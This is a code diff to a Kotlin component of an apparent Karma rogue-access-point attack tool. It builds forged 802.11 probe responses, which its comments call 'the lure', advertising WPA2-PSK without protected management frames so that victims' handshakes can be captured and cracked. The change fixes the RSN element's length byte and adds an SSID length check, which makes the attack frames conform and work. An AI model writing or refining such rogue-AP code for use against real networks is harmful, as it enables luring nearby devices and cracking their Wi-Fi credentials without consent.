@@ -33,9 +33,10 @@ object KarmaFrames {
 
     /** The WPA2-PSK/CCMP RSN IE (element 48): version 1, group CCMP, one
      *  pairwise CCMP, one AKM PSK, capabilities 0 — no PMF, so SAE
-     *  clients stay away exactly as the lucky shot's crackability wants. */
+     *  clients stay away exactly as the lucky shot's crackability wants.
+     *  Length 0x14 = 20 content bytes (security review caught 0x12). */
     fun rsnPskIe(): ByteArray = byteArrayOf(
-        0x30, 0x12, 0x01, 0x00,
+        0x30, 0x14, 0x01, 0x00,
         0x00, 0x0f, 0xac.toByte(), 0x04,
         0x01, 0x00,
         0x00, 0x0f, 0xac.toByte(), 0x04,
@@ -45,9 +46,12 @@ object KarmaFrames {
     )
 
     /** Probe response: the lure. Fixed params (TSF 0, interval 100,
-     *  capability ESS+privacy), then SSID, supported rates and the RSN. */
+     *  capability ESS+privacy), then SSID, supported rates and the RSN.
+     *  SSIDs are max 32 bytes — a longer one means a malformed probe and
+     *  would make our own response non-conformant, so it is refused. */
     fun probeResp(our: ByteArray, client: ByteArray, ssid: String, rsnIe: ByteArray, seq: Int): ByteArray {
         val ssidBytes = ssid.toByteArray()
+        require(ssidBytes.size <= 32) { "SSID over 32 bytes: ${ssidBytes.size}" }
         val body = ByteArray(12)                                   // TSF + interval + cap
         body[8] = 100                                              // interval 100 LE
         body[10] = 0x11                                             // ESS + privacy
